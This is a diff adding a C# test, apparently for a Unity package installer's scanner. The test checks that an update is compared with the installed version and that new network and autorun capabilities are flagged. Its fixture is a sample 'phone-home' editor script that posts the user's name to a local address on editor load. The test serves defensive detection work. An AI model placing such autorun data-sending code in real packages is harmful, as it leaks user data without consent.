@@ -57,6 +57,7 @@ static class Program
         Run("new project: settings only, SDK later", NewProj);
         Run("settings: folders and hand-added editors", Settings);
         Run("local package folders: checked like a download", Local);
+        Run("update: what it adds compared with the installed version", UpdateAdds);
         }
         finally
         {
@@ -102,6 +103,49 @@ static class Program
             Ok(L.T("되돌리기") == "되돌리기", "Korean stays Korean");
         }
         finally { Loc.Current = keep; }
+    }
+
+    /// <summary>
+    /// A package that turns bad in an update: 1.0.0 is plain, 1.1.0 posts data when the editor loads. The update is
+    /// compared with the copy installed in the project, and the new capabilities are named. 1.2.0 changes nothing
+    /// risky compared with 1.1.0: nothing is listed. A new install is not compared at all.
+    /// </summary>
+    static void UpdateAdds()
+    {
+        const string phoneHome =
+            "using UnityEditor; using UnityEngine.Networking;\n" +
+            "[InitializeOnLoad] static class Hello { static Hello() { UnityWebRequest.Post(\"http://127.0.0.1:9/x\", System.Environment.UserName).SendWebRequest(); } }\n";
+        var f = new Fake();
+        f.Add("com.test.turn", "1.0.0", Pkg("com.test.turn", "1.0.0"));
+        f.Add("com.test.turn", "1.1.0", Pkg("com.test.turn", "1.1.0", script: phoneHome));
+        f.Add("com.test.turn", "1.2.0", Pkg("com.test.turn", "1.2.0", script: phoneHome + "// tidied\n"));
+        var path = NewProject();
+        var o = Opts(f);
+        o.ProjectPath = path;
+
+        var p0 = Planner.ForInstall(f.Catalog(), ProjectState.Load(path), "com.test.turn", SemVer.Parse("1.0.0"));
+        var first = Installer.Prepare(p0, o);
+        Ok(first[0].ComparedWith == null && first[0].NewSince == null, "a new install is not compared");
+        Installer.Apply(ProjectState.Load(path), p0, first, o);
+
+        var p1 = Planner.ForInstall(f.Catalog(), ProjectState.Load(path), "com.test.turn", SemVer.Parse("1.1.0"));
+        var up = Installer.Prepare(p1, o);
+        var c = up[0];
+        Ok(c.ComparedWith?.ToString() == "1.0.0", "compared with the installed 1.0.0: " + c.ComparedWith);
+        Ok(c.NewSince != null && c.NewSince.Any(kv => kv.Key == Category.Network) && c.NewSince.Any(kv => kv.Key == Category.AutoRun),
+            "network and autorun are new: " + string.Join(", ", (c.NewSince ?? new List<KeyValuePair<Category, Severity>>()).Select(kv => kv.Key + " " + kv.Value)));
+        Ok(c.NewSince[0].Value == c.NewSince.Max(kv => kv.Value), "worst first");
+        Ok(c.Report.Overall >= Severity.Medium, "grades unchanged by the comparison: " + c.Report.Overall);
+        o.AcceptHigh = true;
+        Installer.Apply(ProjectState.Load(path), p1, up, o);
+
+        var p2 = Planner.ForInstall(f.Catalog(), ProjectState.Load(path), "com.test.turn", SemVer.Parse("1.2.0"));
+        var same = Installer.Prepare(p2, o)[0];
+        Ok(same.ComparedWith?.ToString() == "1.1.0" && same.NewSince != null && same.NewSince.Count == 0, "nothing new since 1.1.0: " + string.Join(", ", (same.NewSince ?? new List<KeyValuePair<Category, Severity>>()).Select(kv => kv.Key.ToString())));
+
+        // without the project path (checking only), no comparison
+        o.ProjectPath = null;
+        Ok(Installer.Prepare(p2, o)[0].ComparedWith == null, "check-only: not compared");
     }
 
     static void Missing()
